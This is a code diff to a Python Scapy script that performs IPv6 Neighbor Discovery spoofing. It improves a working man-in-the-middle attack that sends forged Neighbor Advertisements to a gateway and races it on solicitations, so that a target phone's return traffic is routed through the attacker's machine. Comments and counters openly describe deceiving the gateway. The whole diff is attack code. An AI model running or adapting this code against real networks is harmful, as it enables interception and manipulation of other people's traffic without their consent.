@@ -1,4 +1,4 @@
-﻿#!/usr/bin/env python3
+#!/usr/bin/env python3
 """
 IPv6 NDP 欺骗 v2（调优版）
 
@@ -41,9 +41,9 @@ TARGET_LL = None     # 手机链路本地地址（可选，RA 单播只发给它
 
 running = {"v": True}
 stats = {
-    "ra": 0, "na_reply": 0, "na_to_gw": 0,
+    "ra": 0, "na_reply": 0, "na_gw_ask": 0, "na_to_gw": 0,
     "rx_up": 0, "rx_down": 0, "fwd_up": 0, "fwd_down": 0,
-    "pkts": [], "err": "",
+    "gw_ns": 0, "pkts": [], "err": "",
 }
 learned = set()      # 学习到的其他设备 IPv6 地址
 lock = threading.Lock()
@@ -161,9 +161,8 @@ def ra_loop():
 
 
 def na_to_gateway():
-    """向网关发送 NA，声称学到的设备地址对应我们的 MAC（让回程也经过我们）
-    注意: 只针对学到的「设备」地址（上行源），不针对服务器地址
-    频率降低到 5 秒一次，减少干扰
+    """主动向网关发 NA（unsolicited），声称学到的设备地址对应我们的 MAC
+    格式: R=0(非路由器) S=0(主动) O=1(覆盖缓存)
     """
     while running["v"]:
         try:
@@ -171,7 +170,7 @@ def na_to_gateway():
                 for addr in list(learned)[:20]:
                     na = Ether(src=MY_MAC, dst=GW_MAC) / \
                          IPv6(src=addr, dst=GW_LL, hlim=255) / \
-                         ICMPv6ND_NA(tgt=addr, R=1, S=1, O=1) / \
+                         ICMPv6ND_NA(tgt=addr, R=0, S=0, O=1) / \
                          ICMPv6NDOptDstLLAddr(lladdr=MY_MAC)
                     sendp(na, iface=IFACE_NPF, verbose=0)
                     with lock:
@@ -196,19 +195,22 @@ def handle(pkt):
             esrc = (pkt[Ether].src or "").lower()
             is_gw = (GW_LL and tgt == GW_LL)
             is_known = tgt in learned
-            # 网关在问某个设备（我们学到的）→ 也要抢答
+            # 【核心】网关在问某个设备（我们学到的）→ 抢答，这是让回程经过我们的关键
             is_gw_asking = (GW_MAC and esrc == GW_MAC and is_known)
 
             if not (is_gw or is_gw_asking):
                 return      # 不抢答无关邻居
 
+            # NA 格式修正: R=0(不是路由器) S=1(响应NS) O=1(覆盖缓存)
             na = Ether(src=MY_MAC, dst=pkt[Ether].src) / \
                  IPv6(src=tgt, dst=pkt[IPv6].src, hlim=255) / \
-                 ICMPv6ND_NA(tgt=tgt, R=1 if is_gw else 0, S=1, O=1) / \
+                 ICMPv6ND_NA(tgt=tgt, R=0, S=1, O=1) / \
                  ICMPv6NDOptDstLLAddr(lladdr=MY_MAC)
             sendp(na, iface=IFACE_NPF, verbose=0)
             with lock:
                 stats["na_reply"] += 1
+                if is_gw_asking:
+                    stats["na_gw_ask"] += 1
                 tag = "gw" if is_gw else ("gw-ask" if is_gw_asking else "known")
                 stats["pkts"].append(("NA", tgt[:28], tag))
             return
@@ -373,10 +375,10 @@ def main():
         time.sleep(5)
         el = int(time.time() - t0)
         with lock:
-            print("  [%03ds] RA=%d NA=%d(回复) NA=%d(骗网关) "
+            print("  [%03ds] RA=%d 网关NS=%d NA回复=%d(骗网关=%d) "
                   "上行=%d 下行=%d 转发=%d/%d%s" %
-                  (el, stats["ra"], stats["na_reply"], stats["na_to_gw"],
-                   stats["rx_up"], stats["rx_down"],
+                  (el, stats["ra"], stats["gw_ns"], stats["na_reply"],
+                   stats["na_gw_ask"], stats["rx_up"], stats["rx_down"],
                    stats["fwd_up"], stats["fwd_down"],
                    ("  ERR:" + stats["err"]) if stats["err"] else ""))
 
